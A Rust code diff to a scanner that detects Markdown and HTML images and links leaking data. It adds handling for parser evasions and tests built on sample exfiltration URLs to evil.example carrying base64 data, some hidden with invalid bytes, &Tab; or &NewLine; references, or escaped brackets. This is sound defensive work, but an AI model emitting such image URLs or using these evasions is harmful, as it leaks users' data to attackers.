@@ -112,7 +112,7 @@ pub fn open(cx: &OpenCx<'_>) -> Result<Box<dyn ModuleInstance>, String> {
 impl ModuleInstance for Instance {
     fn scan(&self, text: &[u8], _cx: &ScanCx<'_>, out: &mut Vec<ModFinding>) {
         // Invalid UTF-8 (a stray byte, a window cut mid-character) is not a reason to skip the text: the
-        // parsing below works on bytes, and each URL is taken up to its first invalid byte.
+        // parsing below works on bytes, and an invalid byte in a URL is read as U+FFFD, as renderers do.
         let closes = bracket_pairs(text);
         // Each definition's URL is judged once, however many images refer to it.
         let mut defs = HashMap::new();
@@ -162,14 +162,6 @@ struct Doc<'a> {
     /// Each `<` that opens the angle-bracket destination of a parsed image or link: part of that
     /// destination, not an autolink or a tag.
     dest_angles: HashSet<usize>,
-}
-
-/// The valid UTF-8 prefix of `b`.
-fn utf8_prefix(b: &[u8]) -> &str {
-    match std::str::from_utf8(b) {
-        Ok(s) => s,
-        Err(e) => std::str::from_utf8(&b[..e.valid_up_to()]).unwrap_or_default(),
-    }
 }
 
 impl Instance {
@@ -222,29 +214,30 @@ impl Instance {
                         doc.dest_angles.insert(us - 1);
                     }
                     let v = if image { IMAGE } else { LINK };
-                    let url = utf8_prefix(&t[us..ue]);
-                    self.emit(out, v, Syntax::Markdown, (start, end), url, cut);
+                    let url = String::from_utf8_lossy(&t[us..ue]);
+                    self.emit(out, v, Syntax::Markdown, (start, end), &url, cut);
+                    return;
                 }
             }
             Some(b'[') if image => {
-                let Some(&k) = doc.closes.get(&(j + 1)) else {
+                if let Some(&k) = doc.closes.get(&(j + 1)) {
+                    let label = if k == j + 2 {
+                        &t[i + 1..j]
+                    } else {
+                        &t[j + 2..k]
+                    };
+                    if ref_hit(&doc.defs, label) {
+                        Self::push(out, IMAGE, start, k + 1);
+                    }
                     return;
-                };
-                let label = if k == j + 2 {
-                    &t[i + 1..j]
-                } else {
-                    &t[j + 2..k]
-                };
-                if ref_hit(&doc.defs, label) {
-                    Self::push(out, IMAGE, start, k + 1);
-                }
-            }
-            _ if image => {
-                if ref_hit(&doc.defs, &t[i + 1..j]) {
-                    Self::push(out, IMAGE, start, j + 1);
                 }
             }
             _ => {}
+        }
+        // Not an inline destination or a full or collapsed reference: CommonMark reads `![label]` as a
+        // shortcut reference (`![a](not a link)` with `[a]: url` is the image of `url`, then the text).
+        if image && ref_hit(&doc.defs, &t[i + 1..j]) {
+            Self::push(out, IMAGE, start, j + 1);
         }
     }
 
@@ -252,10 +245,21 @@ impl Instance {
     /// tag inside it is part of its attributes, as in a browser).
     fn angle(&self, t: &[u8], i: usize, tag_until: &mut usize, out: &mut Vec<ModFinding>) {
         let rest = &t[i + 1..];
-        if rest.len() > 3
-            && rest[..3].eq_ignore_ascii_case(b"img")
-            && (is_html_ws(rest[3]) || rest[3] == b'/')
-        {
+        // The HTML tree builder turns an `image` start tag into `img` (WHATWG 13.2.6.4.7).
+        let tag_name = |name: &[u8]| {
+            let n = name.len();
+            rest.len() > n
+                && rest[..n].eq_ignore_ascii_case(name)
+                && (is_html_ws(rest[n]) || rest[n] == b'/')
+        };
+        let name_len = if tag_name(&b"img"[..]) {
+            3
+        } else if tag_name(&b"image"[..]) {
+            5
+        } else {
+            0
+        };
+        if name_len > 0 {
             if i < *tag_until {
                 return;
             }
@@ -264,7 +268,7 @@ impl Instance {
             let Some(end) = end else {
                 return;
             };
-            if img_urls(&t[i + 4..end - 1])
+            if img_urls(&t[i + 1 + name_len..end - 1])
                 .iter()
                 .any(|u| self.hit(u, false))
             {
@@ -279,8 +283,8 @@ impl Instance {
             // No length cap: the scan stops at the next `<`, so autolink scans never overlap.
             for (k, &c) in rest.iter().enumerate() {
                 if c == b'>' {
-                    let url = utf8_prefix(&rest[..k]);
-                    self.emit(out, LINK, Syntax::Autolink, (i, i + 1 + k + 1), url, false);
+                    let url = String::from_utf8_lossy(&rest[..k]);
+                    self.emit(out, LINK, Syntax::Autolink, (i, i + 1 + k + 1), &url, false);
                     return;
                 }
                 if c.is_ascii_whitespace() || c == b'<' {
@@ -476,10 +480,15 @@ fn parse_inline(
     let (us, ue);
     if t.get(p) == Some(&b'<') {
         us = p + 1;
-        // Stops at the next `<`, so angle-bracket destinations never overlap.
+        // Stops at the next unescaped `<`, so angle-bracket destinations never overlap. A backslash-escaped
+        // `<` or `>` is part of the destination (CommonMark).
         let mut k = us;
         while k < t.len() && k - us < MAX_URL && t[k] != b'>' && t[k] != b'\n' && t[k] != b'<' {
-            k += 1;
+            if t[k] == b'\\' && k + 1 < t.len() && t[k + 1] != b'\n' {
+                k += 2;
+            } else {
+                k += 1;
+            }
         }
         count_work(k - us);
         if k - us >= MAX_URL && k < t.len() {
@@ -542,9 +551,22 @@ fn inline_tail(t: &[u8], mut p: usize) -> Option<usize> {
         if q == b'"' || q == b'\'' || q == b'(' {
             let close = if q == b'(' { b')' } else { q };
             let limit = t.len().min(p + 1 + MAX_TITLE);
-            match memchr::memchr(close, &t[p + 1..limit]) {
-                Some(k) => {
-                    p = p + 1 + k + 1;
+            // A backslash-escaped delimiter is part of the title (CommonMark).
+            let mut k = p + 1;
+            let mut closed = None;
+            while k < limit {
+                if t[k] == b'\\' {
+                    k += 2;
+                } else if t[k] == close {
+                    closed = Some(k);
+                    break;
+                } else {
+                    k += 1;
+                }
+            }
+            match closed {
+                Some(c) => {
+                    p = c + 1;
                     while p < t.len() && is_ws(t[p]) {
                         p += 1;
                     }
@@ -665,13 +687,16 @@ fn img_urls(attrs: &[u8]) -> Vec<String> {
             }
             None => break,
         }
-        let value = || decode_refs(utf8_prefix(&attrs[vs..ve]), Syntax::Html);
+        // An invalid byte is read as U+FFFD, as the browser reads it.
+        let raw = || String::from_utf8_lossy(&attrs[vs..ve]);
         if !src && name.eq_ignore_ascii_case(b"src") {
             src = true;
-            urls.push(String::from(value()));
+            let v = raw();
+            urls.push(decode_refs(&v, Syntax::Html).into_owned());
         } else if !srcset && name.eq_ignore_ascii_case(b"srcset") {
             srcset = true;
-            srcset_urls(&value(), &mut urls);
+            let v = raw();
+            srcset_urls(&decode_refs(&v, Syntax::Html), &mut urls);
         }
     }
     urls
@@ -797,11 +822,11 @@ fn definitions(t: &[u8]) -> HashMap<String, (String, bool)> {
         }
         if ue > us {
             let cut = ue - us > MAX_URL;
-            // Taken up to its first invalid byte, like inline destinations.
-            let u = utf8_prefix(&rest[us..ue.min(us + MAX_URL)]);
+            // An invalid byte is read as U+FFFD, as in inline destinations.
+            let u = String::from_utf8_lossy(&rest[us..ue.min(us + MAX_URL)]);
             if !u.is_empty() {
                 m.entry(norm_label(label))
-                    .or_insert_with(|| (String::from(u), cut));
+                    .or_insert_with(|| (u.into_owned(), cut));
             }
         }
     }
@@ -944,24 +969,41 @@ fn char_ref(s: &str, html: bool) -> Option<(char, usize)> {
         };
         char::from_u32(v)?
     } else {
+        // Every HTML named reference for a tab, a line feed or ASCII punctuation: the URL parser strips tabs
+        // and line feeds, and an undecoded `&...;` would read as a parameter separator.
         match body {
-            "amp" => '&',
-            "lt" => '<',
-            "gt" => '>',
-            "quot" => '"',
-            "apos" => '\'',
-            "colon" => ':',
-            "sol" => '/',
-            "bsol" => '\\',
-            "quest" => '?',
-            "equals" => '=',
-            "period" => '.',
+            "Tab" => '\t',
+            "NewLine" => '\n',
+            "excl" => '!',
+            "quot" | "QUOT" => '"',
             "num" => '#',
+            "dollar" => '$',
             "percnt" => '%',
-            "plus" => '+',
-            "commat" => '@',
+            "amp" | "AMP" => '&',
+            "apos" => '\'',
             "lpar" => '(',
             "rpar" => ')',
+            "ast" | "midast" => '*',
+            "plus" => '+',
+            "comma" => ',',
+            "period" => '.',
+            "sol" => '/',
+            "colon" => ':',
+            "semi" => ';',
+            "lt" | "LT" => '<',
+            "equals" => '=',
+            "gt" | "GT" => '>',
+            "quest" => '?',
+            "commat" => '@',
+            "lsqb" | "lbrack" => '[',
+            "bsol" => '\\',
+            "rsqb" | "rbrack" => ']',
+            "Hat" => '^',
+            "lowbar" | "UnderBar" => '_',
+            "grave" | "DiacriticalGrave" => '`',
+            "lcub" | "lbrace" => '{',
+            "verbar" | "vert" | "VerticalLine" => '|',
+            "rcub" | "rbrace" => '}',
             _ => return None,
         }
     };
@@ -1367,5 +1409,94 @@ mod tests {
         let (work, f) = work_of(t.as_bytes());
         assert_eq!(f.len(), 2000);
         assert!(work <= 8 * t.len(), "work {work} for {} bytes", t.len());
+    }
+
+    #[test]
+    fn r3_escaped_delimiter_in_a_title_does_not_end_it() {
+        for img in [
+            format!("![x]({DATA} \"a\\\" b\")"),
+            format!("![x]({DATA} 'a\\' b')"),
+            format!("![x]({DATA} (a\\) b))"),
+        ] {
+            assert_eq!(
+                run(&[], img.as_bytes()),
+                vec![(IMAGE.to_owned(), 0, img.len())],
+                "{img}"
+            );
+        }
+    }
+
+    #[test]
+    fn r3_escaped_angle_in_an_angle_destination_does_not_end_it() {
+        let img = format!("![x](<https://evil.example/p.png?n=a\\>b&d={B64}>)");
+        assert_eq!(
+            run(&[], img.as_bytes()),
+            vec![(IMAGE.to_owned(), 0, img.len())]
+        );
+    }
+
+    #[test]
+    fn r3_failed_inline_destination_falls_back_to_a_shortcut_reference() {
+        for t in [
+            format!("![x](a b)\n\n[x]: {DATA}"),
+            format!("![x][\n\n[x]: {DATA}"),
+        ] {
+            assert_eq!(
+                run(&[], t.as_bytes()),
+                vec![(IMAGE.to_owned(), 0, 4)],
+                "{t:?}"
+            );
+        }
+        // A full reference with an undefined label is not a shortcut reference (CommonMark).
+        let t = format!("![x][nodef]\n\n[x]: {DATA}");
+        assert!(run(&[], t.as_bytes()).is_empty());
+    }
+
+    #[test]
+    fn r3_named_tab_and_newline_references_are_decoded() {
+        for src in [
+            format!("htt&Tab;ps://evil.example/p.png?d={B64}"),
+            format!("ht&NewLine;tps://evil.example/p.png?d={B64}"),
+        ] {
+            let tag = format!("<img src=\"{src}\">");
+            assert_eq!(
+                run(&[], tag.as_bytes()),
+                vec![(HTML_IMG.to_owned(), 0, tag.len())],
+                "{tag}"
+            );
+            let img = format!("![x]({src})");
+            assert_eq!(
+                run(&[], img.as_bytes()),
+                vec![(IMAGE.to_owned(), 0, img.len())],
+                "{img}"
+            );
+        }
+        assert_eq!(
+            decode_refs("a&lowbar;b&comma;c&excl;&Bogus;", Syntax::Markdown),
+            "a_b,c!&Bogus;"
+        );
+    }
+
+    #[test]
+    fn r3_image_start_tag_is_read_as_img() {
+        let tag = format!("<image src=\"{DATA}\">");
+        assert_eq!(
+            run(&[], tag.as_bytes()),
+            vec![(HTML_IMG.to_owned(), 0, tag.len())]
+        );
+        assert!(run(&[], b"<imagery src=\"x\">").is_empty());
+    }
+
+    #[test]
+    fn r3_data_after_an_invalid_byte_is_checked() {
+        let mut img = b"![x](https://evil.example/p.png?n=\xff&d=".to_vec();
+        img.extend_from_slice(format!("{B64})").as_bytes());
+        assert_eq!(run(&[], &img), vec![(IMAGE.to_owned(), 0, img.len())]);
+        let mut tag = b"<img src=\"https://evil.example/p.png?n=\xff&d=".to_vec();
+        tag.extend_from_slice(format!("{B64}\">").as_bytes());
+        assert_eq!(run(&[], &tag), vec![(HTML_IMG.to_owned(), 0, tag.len())]);
+        let mut t = b"![c][1]\n[1]: https://evil.example/c.png?n=\xff&d=".to_vec();
+        t.extend_from_slice(format!("{B64}\n").as_bytes());
+        assert_eq!(run(&[], &t), vec![(IMAGE.to_owned(), 0, 7)]);
     }
 }
